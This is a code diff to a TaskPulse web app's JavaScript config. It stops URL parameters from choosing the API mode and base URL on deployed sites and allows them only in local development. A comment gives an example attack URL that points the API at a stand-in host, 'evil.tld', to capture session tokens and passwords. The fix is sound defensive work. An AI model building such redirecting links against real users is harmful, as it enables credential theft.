@@ -20,17 +20,21 @@ window.TASKPULSE_CONFIG = (function () {
     }
   };
 
-  // Deployment overrides (js/runtime-config.js), then URL parameters (highest priority).
+  // Deployment overrides (js/runtime-config.js) win. On a deployed site the URL must never pick the API:
+  // ?api=http&base=https://evil.tld would otherwise send the user's session token (and password) to that host.
   const runtime = window.TASKPULSE_RUNTIME;
-  if (runtime && typeof runtime === 'object') {
+  const deployed = !!(runtime && typeof runtime === 'object');
+  if (deployed) {
     if (runtime.apiMode === 'http' || runtime.apiMode === 'mock') config.apiMode = runtime.apiMode;
     if (typeof runtime.apiBaseUrl === 'string' && runtime.apiBaseUrl) config.apiBaseUrl = runtime.apiBaseUrl;
   }
 
   try {
     const params = new URLSearchParams(window.location.search);
-    if (params.get('api') === 'http' || params.get('api') === 'mock') config.apiMode = params.get('api');
-    if (params.get('base')) config.apiBaseUrl = params.get('base');
+    if (!deployed) { // local development only
+      if (params.get('api') === 'http' || params.get('api') === 'mock') config.apiMode = params.get('api');
+      if (params.get('base')) config.apiBaseUrl = params.get('base');
+    }
     if (params.get('ics') === '1') config.features.ics = true;
   } catch (e) { /* ignore malformed URL */ }
 
